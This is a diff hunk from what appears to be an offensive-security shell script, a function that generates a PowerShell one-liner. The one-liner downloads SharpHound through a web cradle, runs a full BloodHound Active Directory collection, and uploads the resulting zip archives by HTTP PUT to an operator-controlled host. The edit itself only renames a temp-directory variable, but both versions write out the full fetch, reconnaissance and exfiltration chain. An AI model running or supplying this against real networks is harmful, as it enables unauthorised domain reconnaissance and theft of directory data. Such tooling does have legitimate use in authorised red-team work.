@@ -26,9 +26,9 @@ download_sharphound() {
         return 1
     fi
     output_cmd=$(generate_iwr_cradle SharpHound.ps1)
-    set_windows_tempdir
-    output_cmd+="Invoke-BloodHound -CollectionMethod All -OutputDirectory $windows_tempdir -OutputPrefix 'audit';"
-    output_cmd+='Get-ChildItem -Filter "audit*.zip" -Path '$windows_tempdir' | ForEach-Object { Invoke-WebRequest -Uri "http://'"$http_ip"':'"$http_port"'/$_" -InFile $_.FullName -Method Put -UseBasicParsing };'
+    set_windows_temp_dir
+    output_cmd+="Invoke-BloodHound -CollectionMethod All -OutputDirectory $temp_dir -OutputPrefix 'audit';"
+    output_cmd+='Get-ChildItem -Filter "audit*.zip" -Path '$temp_dir' | ForEach-Object { Invoke-WebRequest -Uri "http://'"$http_ip"':'"$http_port"'/$_" -InFile $_.FullName -Method Put -UseBasicParsing };'
     echo "$output_cmd"
 }
 
